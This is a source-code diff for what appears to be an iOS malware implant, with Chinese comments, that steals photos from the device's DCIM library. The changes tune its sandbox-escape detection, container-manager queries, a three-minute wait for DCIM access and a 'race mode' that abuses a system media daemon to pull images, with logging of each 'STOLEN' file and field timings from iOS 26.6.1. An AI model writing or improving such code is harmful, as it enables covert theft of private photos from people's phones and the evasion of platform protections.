@@ -457,6 +457,11 @@ static BOOL exfilMCMLoad(ExfilMCMAPI *api)
 static NSMutableDictionary<NSString *, NSArray *> *gExfilLeases = nil;
 
 // 与宿主 MCMActivateContainerPath 等价：查 root + activate 扩展 + 入字典持有
+// 只有首轮把 flags/part 全组合试一遍；之后每轮只打主组合（0x900000000/part 0）。
+// 26.x 上 MCM 被拒时每次查询要 0.3~0.4s，6 组合 × 13 class × 7 ident 一轮要半分钟，
+// 逃逸检测/DirectMode 全被压在后面，宿主被杀就一无所获。
+static int gExfilMcmDeep = 1;
+
 static NSString *exfilMCMContainerPath(uint64_t cls, NSString *identifier, NSString **errOut)
 {
     ExfilMCMAPI api;
@@ -497,9 +502,11 @@ static NSString *exfilMCMContainerPath(uint64_t cls, NSString *identifier, NSStr
     void *query = NULL;
     void *result = NULL;
     NSString *lastErr = nil;
-    for (int fi = 0; fi < 2 && !result; fi++)
+    int flagN = gExfilMcmDeep ? 2 : 1;
+    int partN = gExfilMcmDeep ? 3 : 1;
+    for (int fi = 0; fi < flagN && !result; fi++)
     {
-        for (int pi = 0; pi < 3 && !result; pi++)
+        for (int pi = 0; pi < partN && !result; pi++)
         {
             void *q = api.queryCreate();
             if (!q) { lastErr = @"query create failed"; break; }
@@ -602,6 +609,24 @@ static NSString *exfilMCMPhotosMediaDir(void)
         @"com.apple.assetsd",
         @"com.apple.Photos",
     ];
+    // 0) 快探：26.x 上真正会回 root 的就是 cls=2 的相册 App 自身容器
+    //    （Nov 26.6.1 实测：cls=2 ident=com.apple.mobileslideshow 能回 root，
+    //     只是逃逸前 readdir 是 EPERM）。先用 2 个 identifier 试一次，命中就返回，
+    //     不必再走 91 次全量点查。
+    for (NSString *fastId in @[@"com.apple.mobileslideshow", @"mobile"])
+    {
+        NSString *ferr = nil;
+        NSString *froot = exfilMCMContainerPath(2, fastId, &ferr);
+        if (froot.length == 0) continue;
+        NSFileManager *ffm = [NSFileManager defaultManager];
+        if ([ffm contentsOfDirectoryAtPath:
+                [froot stringByAppendingPathComponent:@"DCIM"] error:nil])
+        {
+            exfilLog(@"MCM fast hit ident=%@ root=%@", fastId, froot);
+            return froot;
+        }
+    }
+
     // 两阶段：先全部 activate 入字典（防后进租约踢掉先进租约），再统一读
     // 阶段 1：点查 + activate，只收集（identifier, class, root, act）四元组
     NSMutableArray *found = [NSMutableArray new];
@@ -679,6 +704,8 @@ static NSString *exfilMCMPhotosMediaDir(void)
             return mediaSub;
         }
     }
+    // 首轮全组合已跑完，后续轮次只打主组合
+    gExfilMcmDeep = 0;
     return nil;
 }
 
@@ -765,22 +792,22 @@ static BOOL exfilSandboxEscaped(void)
         @"/var/mobile",
         @"/",
     ];
+    // 只有 DCIM 能列才叫逃逸生效：26.6.1 实测逃逸前
+    // Containers/Data/Application 也能回「空数组」（不报错），按它判会提前走直读空转。
+    // 其余路径只打日志。
     BOOL escaped = NO;
     for (NSString *p in paths)
     {
         errno = 0;
         NSArray *a = [fm contentsOfDirectoryAtPath:p error:nil];
         int e = errno;
-        if (a && ([p hasSuffix:@"/Media/DCIM"] ||
-                   [p hasSuffix:@"/Containers/Data/Application"]))
-            escaped = YES;
+        BOOL hard = [p hasSuffix:@"/Media/DCIM"];
+        if (a && hard) escaped = YES;
         if (!probed)
         {
             exfilLog(@"escape probe %@ -> %@ errno=%d n=%lu%s", p,
                      a ? @"ok" : @"denied", e, (unsigned long)a.count,
-                     (a && ([p hasSuffix:@"/Media/DCIM"] ||
-                              [p hasSuffix:@"/Containers/Data/Application"]))
-                         ? " (strong)" : "");
+                     hard ? " (hard)" : "");
         }
     }
     probed = YES;
@@ -792,6 +819,17 @@ static void exfilDirectMode(void)
     exfilLog(@"direct mode: sandbox escape active");
 
     NSString *dcim = @"/private/var/mobile/Media/DCIM";
+    // 逃逸刚生效时 DCIM 可能还要一会儿才可读（内核 patch 与 sandbox 刷新不同步），
+    // 这里最多等 3 分钟，别一次 denied 就收工。
+    NSFileManager *wfm = [NSFileManager defaultManager];
+    for (int w = 0; w < 60; w++)
+    {
+        if ([wfm contentsOfDirectoryAtPath:dcim error:nil]) break;
+        if (w == 0 || w % 5 == 4)
+            exfilLog(@"direct mode: DCIM not readable yet (%ds)", w * 3);
+        sleep(3);
+    }
+
     for (int d = 100; d <= 199; d++)
     {
         NSString *dir = [dcim stringByAppendingPathComponent:
@@ -1144,9 +1182,11 @@ static void exfilRaceMode(void)
     if (targets.count)
     {
         // assetResources 命中：逐文件 200x200 缩图请求
-    // 列表分支：逐张包内存池 + 每偷 5 张歇 1 秒，把内存曲线压平
-    for (NSString *target in targets)
+    // 列表分支：逐张包内存池 + 每偷 5 张歇 1 秒，把内存曲线压平；最多前 60 张
+    NSUInteger limit = MIN(targets.count, (NSUInteger)60);
+    for (NSUInteger ti = 0; ti < limit; ti++)
     {
+        NSString *target = targets[ti];
         @autoreleasepool
         {
         BOOL got = NO;
@@ -1167,9 +1207,13 @@ static void exfilRaceMode(void)
     }
     else
     {
-    for (int d = 100; d <= 199; d++)
+    // 列不出目录就只能蒙编号。26.x 上 daemon 每次请求要几百 ms，
+    // 9999 × 3 × 3 根本跑不完，给 60 次尝试的预算（够盖 IMG_0001..0019 的全部扩展名）。
+    int tries = 0;
+    BOOL stop = NO;
+    for (int d = 100; d <= 199 && !stop; d++)
     {
-        for (int img = 1; img <= 9999; img++)
+        for (int img = 1; img <= 200 && !stop; img++)
         {
             BOOL got = NO;
             for (int e = 0; e < 3 && !got; e++)
@@ -1183,10 +1227,12 @@ static void exfilRaceMode(void)
                     if (got) exfilLog(@"STOLEN %@ delay=%d", target.lastPathComponent, delays[a]);
                     usleep(2000);
                 }
+                if (++tries >= 60) { stop = YES; break; }
             }
             if (got) stolen++;
         }
     }
+    exfilLog(@"race mode: %d tries", tries);
     }
     exfilLog(@"race mode done, stolen=%d", stolen);
 }
@@ -2005,26 +2051,42 @@ static void exfilRun(void)
         NSString *mcmMedia = nil;
         BOOL escapeSeen = NO;
         int escapeSeenLogged = 0;
+        int raced = 0;
         const int kPollSeconds = 30 * 60;
-        for (int i = 0; i < kPollSeconds && !mcmMedia; i += 5)
+        for (int i = 0; i < kPollSeconds; i += 3)
         {
-            mcmMedia = exfilMCMPhotosMediaDir();
-            if (mcmMedia) break;
-
+            // ① 先探逃逸：26.6.1 上 MCM 全程被拒，只有 DCIM 可读才是真信号。
+            //    以前把 MCM 放在前面，被拒时一轮要半分钟，宿主一被回收就什么都拿不到。
             BOOL escaped = exfilSandboxEscaped();
-            if (escaped && !escapeSeen)
+            if (escaped)
             {
                 escapeSeen = YES;
-                exfilLog(@"poll: sandbox escape ACTIVE after %ds, MCM still retrying", i);
-            }
-            if (escaped && !mcmMedia && escapeSeenLogged < 3)
-            {
-                // 逃逸已生效但 MCM 未命中：直接走直读，别再磨
-                escapeSeenLogged++;
-                exfilLog(@"poll: escape active, going direct mode");
+                if (!escapeSeenLogged)
+                {
+                    escapeSeenLogged = 1;
+                    exfilLog(@"poll: sandbox escape ACTIVE after %ds, go direct", i);
+                }
                 break;
             }
-            sleep(5);
+
+            // ② MCM 只在头 2 分钟试：它要的是宿主 MobileHouseArrest 还在的时候，
+            //    拖久了窗口就没了；仍回到「全组合」也只耗首轮一次。
+            if (i < 120)
+            {
+                mcmMedia = exfilMCMPhotosMediaDir();
+                if (mcmMedia) break;
+            }
+
+            // ③ 每 45 秒借 mediaanalysisd 的手抢一轮（不依赖文件系统可读），
+            //    逃逸一直不来时这是唯一能出图的路径，最多 2 轮。
+            if (wantAlbum && i > 0 && i % 45 == 0 && raced < 2)
+            {
+                raced++;
+                exfilLog(@"poll: no escape at %ds, race attempt %d", i, raced);
+                exfilRaceMode();
+            }
+
+            sleep(3);
         }
         if (mcmMedia)
         {
